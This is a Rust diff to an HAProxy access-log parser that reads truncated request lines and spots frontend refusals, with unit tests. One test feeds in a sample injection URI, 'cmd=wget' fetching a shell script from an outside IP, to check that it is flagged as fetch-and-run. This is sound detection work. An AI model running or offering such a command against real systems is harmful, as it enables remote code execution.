@@ -42,6 +42,24 @@ impl ParsedRequest {
             _ => false,
         }
     }
+
+    /// True when the frontend answered an error itself, before any backend
+    /// was chosen (`fe_https/<NOSRV>` with 4xx/5xx): the request named no
+    /// site HAProxy serves, or was refused on the way to one. Not the
+    /// gateway's own redirects (301 to https, 302 to the sign-in page), and
+    /// not a 503 from a chosen backend with no server up (`be_x/<NOSRV>`).
+    /// Nor the refusals that say nothing about the name asked for: a
+    /// zero-trust 401 (not signed in), a 429 (rate limits) and the
+    /// frontend's 503 (sign-in service not answering).
+    pub fn refused_by_frontend(&self) -> bool {
+        if self.status < 400 || matches!(self.status, 401 | 429 | 503) {
+            return false;
+        }
+        let Some(proxy) = self.backend.strip_suffix("/<NOSRV>") else {
+            return false;
+        };
+        proxy == self.frontend.trim_end_matches('~')
+    }
 }
 
 /// Parse one HAProxy access-log line without regular expressions.
@@ -79,8 +97,10 @@ pub fn parse_access_line(line: &str, sigs: &SignatureEngine) -> Option<ParsedReq
     let ts = parse_stamp(stamp_str);
     let term = next_token(remainder).map(|(t, _)| t).unwrap_or("");
 
-    // 4. Tail: "<METHOD> <URI> HTTP/<ver>" or "<BADREQ>"
-    let Some((tail_start, method, uri, protocol)) = parse_access_tail(remainder) else {
+    // 4. Tail: "<METHOD> <URI> HTTP/<ver>", a request line HAProxy cut at
+    //    its log line limit (no protocol: left empty), or "<BADREQ>".
+    let tail = parse_access_tail(remainder).or_else(|| parse_cut_tail(remainder));
+    let Some((tail_start, method, uri, protocol)) = tail else {
         let trimmed = remainder.trim_end();
         if let Some(before_badreq) = trimmed.strip_suffix("<BADREQ>") {
             let request_id = find_labelled_field(before_badreq, "id=").unwrap_or("");
@@ -508,6 +528,33 @@ fn parse_access_tail(remainder: &str) -> Option<(usize, &str, &str, &str)> {
     Some((method_start, method, uri, proto))
 }
 
+/// A request line HAProxy cut off at its log line limit: no trailing
+/// "HTTP/x", so `parse_access_tail` cannot find where the URI ends. The
+/// fields before `%r` are written by the template and hold no spaces (host
+/// and user agent are reduced to one token), and `auth_user=` is the last
+/// of them: the token after its value is the method, the rest is as much of
+/// the URI as was logged. Dropping these lines hid any request long enough
+/// to be cut -- exactly where long injections live.
+fn parse_cut_tail(remainder: &str) -> Option<(usize, &str, &str, &str)> {
+    let label = remainder.find(" auth_user=")? + 1;
+    let value_end = remainder[label..].find(' ')? + label;
+    let method_start = value_end + 1;
+    let rest = &remainder[method_start..];
+    let method_end = rest.find(' ')?;
+    let method = &rest[..method_end];
+    if !(3..=10).contains(&method.len()) || !method.bytes().all(|b| b.is_ascii_uppercase()) {
+        return None;
+    }
+    let uri = rest[method_end + 1..].trim_end();
+    if uri.is_empty() {
+        return None;
+    }
+    // A URI holds no spaces: anything after one is the start of the
+    // protocol the cut went through (" HTT").
+    let uri = uri.split(' ').next().unwrap_or(uri);
+    Some((method_start, method, uri, ""))
+}
+
 #[inline]
 fn rfind_ws(b: &[u8]) -> Option<usize> {
     let mut i = b.len();
@@ -609,6 +656,91 @@ mod tests {
         assert_eq!(parsed2.host, "");
         assert_eq!(parsed2.request_id, "");
         assert_eq!(parsed2.ban_reason, "");
+    }
+
+    // HAProxy cuts a log line at its length limit, dropping the trailing
+    // protocol: the request is still read, as far as it was logged.
+    #[test]
+    fn a_request_line_cut_by_haproxy_is_still_read() {
+        let sigs = SignatureEngine::builtin();
+        let head = "2026-04-12T10:00:00+00:00 gw haproxy[1]: 203.0.113.9:12345 \
+                    [12/Apr/2026:10:00:00.000] fe_https~ be_app/s1 0/0/1/2/3 200 123 ---- \
+                    1/1/0/0/0 0/0 id=abc host=app.example ua=curl/8.0 auth_user=- ";
+        let long = format!("GET /search?q={}&x=;id", "a".repeat(700));
+        let cut = format!("{head}{}", &long[..600]);
+        let req = parse_access_line(&cut, &sigs).expect("a cut line is read");
+        assert_eq!(req.method, "GET");
+        assert!(req.path.starts_with("/search"));
+        assert_eq!(req.protocol, "", "the protocol was cut off");
+        assert_eq!(req.host, "app.example");
+        assert_eq!(req.request_id, "abc");
+
+        // What survived the cut is checked like any request.
+        let attack = format!(
+            "{head}GET /x?cmd=wget+http://198.51.100.1/a.sh{}",
+            "b".repeat(900)
+        );
+        let req = parse_access_line(&attack, &sigs).expect("read");
+        assert_eq!(req.query_flag, "fetch-and-run");
+
+        // Cut inside the protocol: the fragment is not part of the URI.
+        let mid = format!("{head}GET /long/{} HTT", "c".repeat(50));
+        let req = parse_access_line(&mid, &sigs).expect("read");
+        assert!(req.path.ends_with('c'), "{}", req.path);
+
+        // A complete line is unchanged, and <BADREQ> is still a bad request.
+        let whole = format!("{head}GET /ok HTTP/1.1");
+        assert_eq!(
+            parse_access_line(&whole, &sigs).unwrap().protocol,
+            "HTTP/1.1"
+        );
+        let bad = format!("{head}<BADREQ>");
+        assert!(parse_access_line(&bad, &sigs).unwrap().bad_request);
+        // No method after the fields: not a request line.
+        let junk = format!("{head}lowercase /x");
+        assert!(parse_access_line(&junk, &sigs).is_none());
+    }
+
+    // Only the frontend's own refusals name a host it does not serve: its
+    // redirects and a chosen backend's 503 are not invalid-host evidence.
+    #[test]
+    fn frontend_refusal_excludes_redirects_and_backend_503() {
+        let sigs = SignatureEngine::builtin();
+        let line = |frontend: &str, backend: &str, status: u16| {
+            format!(
+                "2026-04-12T10:00:00+00:00 gw haproxy[1]: 203.0.113.9:12345 \
+                 [12/Apr/2026:10:00:00.000] {frontend} {backend} 0/0/1/2/3 {status} 0 ---- \
+                 GET /x HTTP/1.1"
+            )
+        };
+        let refused = |frontend: &str, backend: &str, status: u16| {
+            parse_access_line(&line(frontend, backend, status), &sigs)
+                .expect("should parse")
+                .refused_by_frontend()
+        };
+        assert!(refused("fe_https~", "fe_https/<NOSRV>", 400));
+        assert!(refused("fe_https~", "fe_https/<NOSRV>", 404));
+        assert!(refused("fe_http", "fe_http/<NOSRV>", 451));
+        assert!(
+            !refused("fe_https~", "fe_https/<NOSRV>", 302),
+            "sign-in redirect"
+        );
+        assert!(
+            !refused("fe_http", "fe_http/<NOSRV>", 301),
+            "https redirect"
+        );
+        assert!(!refused("fe_https~", "be_site/<NOSRV>", 503), "site down");
+        assert!(
+            !refused("fe_https~", "be_site/srv1", 404),
+            "a site's own 404"
+        );
+        // Refusals that say nothing about the name asked for.
+        assert!(!refused("fe_https~", "fe_https/<NOSRV>", 401), "zero trust");
+        assert!(!refused("fe_https~", "fe_https/<NOSRV>", 429), "rate limit");
+        assert!(
+            !refused("fe_https~", "fe_https/<NOSRV>", 503),
+            "sign-in down"
+        );
     }
 
     #[test]
